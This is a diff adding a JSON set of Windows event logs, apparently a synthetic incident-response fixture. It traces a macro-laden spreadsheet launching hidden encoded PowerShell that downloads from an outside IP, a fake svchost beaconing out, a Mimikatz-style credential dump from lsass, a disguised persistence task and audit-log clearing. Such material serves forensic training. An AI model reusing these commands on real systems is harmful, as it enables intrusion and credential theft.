@@ -1,0 +1,161 @@
+[
+  {
+    "TimeCreated": "2026-03-10T06:53:00.000Z",
+    "EventID": 4624,
+    "Computer": "WS02.meridian.local",
+    "Description": "An account was successfully logged on.",
+    "LogonType": 2,
+    "TargetUserName": "schen",
+    "IpAddress": "-",
+    "LogonProcessName": "User32"
+  },
+  {
+    "TimeCreated": "2026-03-10T08:21:00.000Z",
+    "EventID": 4624,
+    "Computer": "WS02.meridian.local",
+    "Description": "An account was successfully logged on.",
+    "LogonType": 2,
+    "TargetUserName": "schen",
+    "IpAddress": "-",
+    "LogonProcessName": "User32"
+  },
+  {
+    "TimeCreated": "2026-03-10T22:08:00.000Z",
+    "EventID": 4624,
+    "Computer": "WS02.meridian.local",
+    "Description": "An account was successfully logged on.",
+    "LogonType": 2,
+    "TargetUserName": "schen",
+    "IpAddress": "-",
+    "LogonProcessName": "User32"
+  },
+  {
+    "TimeCreated": "2026-03-11T00:52:00.000Z",
+    "EventID": 4624,
+    "Computer": "WS02.meridian.local",
+    "Description": "An account was successfully logged on.",
+    "LogonType": 2,
+    "TargetUserName": "schen",
+    "IpAddress": "-",
+    "LogonProcessName": "User32"
+  },
+  {
+    "TimeCreated": "2026-03-11T03:43:00.000Z",
+    "EventID": 4624,
+    "Computer": "WS02.meridian.local",
+    "Description": "An account was successfully logged on.",
+    "LogonType": 2,
+    "TargetUserName": "schen",
+    "IpAddress": "-",
+    "LogonProcessName": "User32"
+  },
+  {
+    "TimeCreated": "2026-03-12T14:23:17.000Z",
+    "EventID": 4688,
+    "Computer": "WS02.meridian.local",
+    "Description": "A new process has been created.",
+    "NewProcessName": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+    "ParentProcessName": "C:\\Windows\\explorer.exe",
+    "SubjectUserName": "schen",
+    "CommandLine": "\"EXCEL.EXE\" \"C:\\Users\\schen\\Downloads\\Q1_2026_Bonus_Review.xlsm\""
+  },
+  {
+    "TimeCreated": "2026-03-12T14:23:29.000Z",
+    "EventID": 4688,
+    "Computer": "WS02.meridian.local",
+    "Description": "A new process has been created.",
+    "NewProcessName": "C:\\Windows\\System32\\cmd.exe",
+    "ParentProcessName": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+    "SubjectUserName": "schen",
+    "CommandLine": "cmd.exe /c powershell -nop -w hidden -enc aQBlAHgAIAAoAG4AZQB3AC0AbwBiAGoAZQBjAHQAIABuAGUAdAAuAHcAZQBiAGMAbABpAGUAbgB0ACkALgBkAG8AdwBuAGwAbwBhAGQAcwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwAxADAANAAuADIANAA4AC4AOADkAC4AMQA3ADIALwB1AHAAZABhAHQAZQAnACkA"
+  },
+  {
+    "TimeCreated": "2026-03-12T14:23:31.000Z",
+    "EventID": 4688,
+    "Computer": "WS02.meridian.local",
+    "Description": "A new process has been created.",
+    "NewProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "ParentProcessName": "C:\\Windows\\System32\\cmd.exe",
+    "SubjectUserName": "schen",
+    "CommandLine": "powershell -nop -w hidden -enc aQBlAHgAIAAoAG4AZQB3AC0AbwBiAGoAZQBjAHQAIABuAGUAdAAuAHcAZQBiAGMAbABpAGUAbgB0ACkALgBkAG8AdwBuAGwAbwBhAGQAcwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwAxADAANAAuADIANAA4AC4AOADkAC4AMQA3ADIALwB1AHAAZABhAHQAZQAnACkA"
+  },
+  {
+    "TimeCreated": "2026-03-12T14:23:39.000Z",
+    "EventID": 4688,
+    "Computer": "WS02.meridian.local",
+    "Description": "A new process has been created.",
+    "NewProcessName": "C:\\Users\\schen\\AppData\\Local\\Temp\\svchost.exe",
+    "ParentProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "SubjectUserName": "schen",
+    "CommandLine": "C:\\Users\\schen\\AppData\\Local\\Temp\\svchost.exe -k netsvcs"
+  },
+  {
+    "TimeCreated": "2026-03-12T14:23:42.000Z",
+    "EventID": 5156,
+    "Computer": "WS02.meridian.local",
+    "Description": "The Windows Filtering Platform has permitted a connection.",
+    "Application": "C:\\Users\\schen\\AppData\\Local\\Temp\\svchost.exe",
+    "Direction": "Outbound",
+    "DestAddress": "104.248.89.172",
+    "DestPort": 443,
+    "Protocol": 6
+  },
+  {
+    "TimeCreated": "2026-03-13T02:14:33.000Z",
+    "EventID": 4688,
+    "Computer": "WS02.meridian.local",
+    "Description": "A new process has been created.",
+    "NewProcessName": "C:\\Users\\schen\\AppData\\Local\\Temp\\update.exe",
+    "ParentProcessName": "C:\\Users\\schen\\AppData\\Local\\Temp\\svchost.exe",
+    "SubjectUserName": "schen",
+    "CommandLine": "C:\\Users\\schen\\AppData\\Local\\Temp\\update.exe sekurlsa::logonpasswords exit"
+  },
+  {
+    "TimeCreated": "2026-03-13T02:14:33.000Z",
+    "EventID": 4663,
+    "Computer": "WS02.meridian.local",
+    "Description": "An attempt was made to access an object.",
+    "SubjectUserName": "schen",
+    "ObjectName": "C:\\Windows\\System32\\lsass.exe",
+    "AccessMask": "0x1010",
+    "ProcessName": "C:\\Users\\schen\\AppData\\Local\\Temp\\update.exe"
+  },
+  {
+    "TimeCreated": "2026-03-13T02:18:05.000Z",
+    "EventID": 4698,
+    "Computer": "WS02.meridian.local",
+    "Description": "A scheduled task was created.",
+    "SubjectUserName": "schen",
+    "TaskName": "\\Microsoft\\Windows\\EdgeUpdate\\MicrosoftEdgeUpdateCheck",
+    "TaskContent": "<Exec><Command>C:\\Users\\schen\\AppData\\Local\\Temp\\svchost.exe</Command><Arguments>-k netsvcs</Arguments></Exec><Triggers><TimeTrigger><Repetition><Interval>PT6H</Interval></Repetition></TimeTrigger></Triggers>"
+  },
+  {
+    "TimeCreated": "2026-03-13T03:42:11.000Z",
+    "EventID": 4624,
+    "Computer": "WS02.meridian.local",
+    "Description": "An account was successfully logged on.",
+    "LogonType": 3,
+    "TargetUserName": "mthompson",
+    "IpAddress": "-",
+    "LogonProcessName": "NtLmSsp",
+    "AuthenticationPackageName": "NTLM"
+  },
+  {
+    "TimeCreated": "2026-03-17T04:15:00.000Z",
+    "EventID": 1102,
+    "Computer": "WS02.meridian.local",
+    "Description": "The audit log was cleared.",
+    "SubjectUserName": "schen",
+    "SubjectDomainName": "MERIDIAN"
+  },
+  {
+    "TimeCreated": "2026-03-17T04:15:05.000Z",
+    "EventID": 4624,
+    "Computer": "WS02.meridian.local",
+    "Description": "An account was successfully logged on.",
+    "LogonType": 2,
+    "TargetUserName": "schen",
+    "IpAddress": "-",
+    "LogonProcessName": "User32"
+  }
+]
